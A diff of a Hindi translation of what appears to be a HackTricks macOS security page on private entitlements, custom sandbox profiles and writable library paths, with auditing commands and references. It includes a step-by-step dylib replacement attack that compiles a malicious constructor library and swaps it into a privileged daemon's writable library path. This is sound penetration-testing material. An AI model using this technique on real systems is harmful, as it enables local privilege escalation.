+### <span class="translation-source-anchor" id="what-they-are"></span>ये क्या हैं
 
-`com.apple.private.*` से prefixed entitlements **Apple-internal APIs** तक access प्रदान करते हैं, जो documented नहीं हैं और third-party developers के लिए उपलब्ध नहीं हैं। Private entitlements वाले third-party binaries इन्हें enterprise cert, MDM या non-App-Store distribution के माध्यम से प्राप्त करते थे।
+`com.apple.private.*` उपसर्ग वाले एंटाइटलमेंट **Apple के आंतरिक API** तक पहुँच देते हैं, जो दस्तावेज़ीकृत नहीं हैं और तीसरे पक्ष के डेवलपरों के लिए उपलब्ध नहीं हैं। निजी एंटाइटलमेंट वाले तीसरे-पक्ष के बाइनरी ने इन्हें एंटरप्राइज़ प्रमाणपत्र, MDM या गैर-App Store वितरण के माध्यम से प्राप्त किया।
 
-### Dangerous Private Entitlements
+### <span class="translation-source-anchor" id="dangerous-private-entitlements"></span>खतरनाक निजी एंटाइटलमेंट
 
-| Entitlement | Capability |
+| एंटाइटलमेंट | क्षमता |
 |---|---|
-| `com.apple.private.tcc.manager` | Full TCC database read/write |
-| `com.apple.private.tcc.allow` | Specific TCC services तक access |
-| `com.apple.private.security.no-sandbox` | Sandbox के बिना run करना |
-| `com.apple.private.iokit` | Direct IOKit driver access |
-| `com.apple.private.kernel.\*` | Kernel interface access |
-| `com.apple.private.xpc.launchd.job-label` | launchd jobs को register/manage करना |
-| `com.apple.rootless.install` | SIP-protected paths में write करना |
+| `com.apple.private.tcc.manager` | TCC डेटाबेस को पूरी तरह पढ़ना/लिखना |
+| `com.apple.private.tcc.allow` | निर्दिष्ट TCC सेवाओं तक पहुँच |
+| `com.apple.private.security.no-sandbox` | सैंडबॉक्स के बिना चलाना |
+| `com.apple.private.iokit` | IOKit ड्राइवर तक सीधी पहुँच |
+| `com.apple.private.kernel.\*` | कर्नेल इंटरफ़ेस तक पहुँच |
+| `com.apple.private.xpc.launchd.job-label` | launchd जॉब पंजीकृत/प्रबंधित करना |
+| `com.apple.rootless.install` | SIP-सुरक्षित पथों पर लिखना |
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-3"></span>खोज
+
 ```bash
 # Find third-party binaries with private entitlements
 find /Applications /usr/local -type f -perm +111 -exec sh -c '
-ents=$(codesign -d --entitlements - "{}" 2>&1)
-echo "$ents" | grep -q "com.apple.private" && {
-echo "=== {} ==="
-echo "$ents" | grep "com.apple.private" | head -10
-}
+  ents=$(codesign -d --entitlements - "{}" 2>&1)
+  echo "$ents" | grep -q "com.apple.private" && {
+    echo "=== {} ==="
+    echo "$ents" | grep "com.apple.private" | head -10
+  }
 ' \; 2>/dev/null
 
 # Using the scanner
@@ -305,15 +326,17 @@ SELECT path FROM executables
 WHERE privateEnts = 1 AND isAppleBin = 0
 ORDER BY privileged DESC;"
 ```
+
 ---
 
-## कस्टम Sandbox Profiles (SBPL)
+## <span class="translation-source-anchor" id="custom-sandbox-profiles-sbpl"></span>कस्टम सैंडबॉक्स प्रोफ़ाइल (SBPL)
 
-### ये क्या हैं
+### <span class="translation-source-anchor" id="what-they-are-1"></span>ये क्या हैं
 
-Binaries, SBPL (Seatbelt Profile Language) में लिखे गए **कस्टम Sandbox Profiles** के साथ आ सकते हैं। ये Profiles default App Sandbox की तुलना में अधिक प्रतिबंधात्मक OR **अधिक permissive** हो सकते हैं।
+बाइनरी SBPL (Seatbelt Profile Language) में लिखी गई **कस्टम सैंडबॉक्स प्रोफ़ाइलों** के साथ वितरित हो सकते हैं। ये प्रोफ़ाइल डिफ़ॉल्ट App Sandbox से अधिक प्रतिबंधात्मक या **अधिक अनुमतिपूर्ण** हो सकती हैं।
 
-### कस्टम Profiles का Auditing
+### <span class="translation-source-anchor" id="auditing-custom-profiles"></span>कस्टम प्रोफ़ाइलों का ऑडिट
+
 ```bash
 # Find custom sandbox profiles
 find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
@@ -329,15 +352,17 @@ find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
 # Example: Audit a sandbox profile for overly permissive rules
 cat /path/to/custom.sb | grep "(allow" | sort -u
 ```
+
 ---
 
-## Writable Library Paths
+## <span class="translation-source-anchor" id="writable-library-paths"></span>लिखने योग्य लाइब्रेरी पथ
 
-### वे क्या हैं
+### <span class="translation-source-anchor" id="what-they-are-2"></span>वे क्या हैं
 
-जब कोई binary dynamic library को ऐसे path से load करता है जिस पर current user **write** कर सकता है, तो उस library को malicious code से replace किया जा सकता है।
+जब कोई बाइनरी किसी ऐसे पथ से डायनेमिक लाइब्रेरी लोड करती है, जिस पर मौजूदा उपयोगकर्ता **लिख सकता है**, तो उस लाइब्रेरी को दुर्भावनापूर्ण कोड से बदला जा सकता है।
 
-### Discovery
+### <span class="translation-source-anchor" id="discovery-4"></span>खोज
+
 ```bash
 # Using the scanner — find privileged binaries loading from writable paths
 sqlite3 /tmp/executables.db "
@@ -351,10 +376,12 @@ LIMIT 30;"
 
 # Manual check: list library dependencies and check writability
 otool -L /path/to/binary | awk '{print $1}' | while read lib; do
-[ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
+  [ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
 done
 ```
-### Attack: Dylib Replacement
+
+### <span class="translation-source-anchor" id="attack-dylib-replacement"></span>हमला: Dylib प्रतिस्थापन
+
 ```bash
 # 1. Find the writable library
 otool -L /path/to/target-daemon | grep "/usr/local\|/opt\|Library"
@@ -367,24 +394,27 @@ cat > /tmp/evil.c << 'EOF'
 #include <stdio.h>
 __attribute__((constructor))
 void evil(void) {
-system("id > /tmp/escalated.txt");
+    system("id > /tmp/escalated.txt");
 }
 EOF
 cc -shared -o /tmp/evil.dylib /tmp/evil.c \
--Wl,-reexport_library,/tmp/original.dylib
+   -Wl,-reexport_library,/tmp/original.dylib
 
 # 4. Replace the library
 cp /tmp/evil.dylib /path/to/writable.dylib
 
 # 5. When the daemon restarts, it loads the evil dylib with daemon privileges
 ```
+
+
+
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Apple Developer — Code Signing Guide](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
-- [2] [Apple Developer — App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
-- [3] [Apple Developer — Entitlements](https://developer.apple.com/documentation/bundleresources/entitlements)
-- [4] [XNU — `bsd/sys/codesign.h` (`CS_OPS_*` operations and `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
-- [5] [XNU — `bsd/kern/kern_proc.c` (`csops` / `CS_OPS_CLEAR_LV` handler)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
-- [6] [macOS Sandbox Escapes का एक नया युग: एक अनदेखे Attack Surface में गहराई से जाना और 10+ नई Vulnerabilities का पता लगाना](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [7] [CVE-2025-31191 का विश्लेषण: macOS security-scoped bookmarks-आधारित Sandbox Escape](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
+- [1] [Apple Developer — कोड साइनिंग गाइड](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
+- [2] [Apple Developer — ऐप सैंडबॉक्स](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
+- [3] [Apple Developer — एंटाइटलमेंट](https://developer.apple.com/documentation/bundleresources/entitlements)
+- [4] [XNU — `bsd/sys/codesign.h` (`CS_OPS_*` ऑपरेशन और `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
+- [5] [XNU — `bsd/kern/kern_proc.c` (`csops` / `CS_OPS_CLEAR_LV` हैंडलर)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
+- [6] [macOS सैंडबॉक्स से बच निकलने का नया युग: एक अनदेखे हमले के क्षेत्र में गहराई से पड़ताल और 10 से अधिक नई कमज़ोरियों का पता लगाना](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [7] [CVE-2025-31191 का विश्लेषण: macOS सिक्योरिटी-स्कोप्ड बुकमार्क पर आधारित सैंडबॉक्स से बच निकलने का तरीका](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
 {{#include ../../../banners/hacktricks-training.md}}
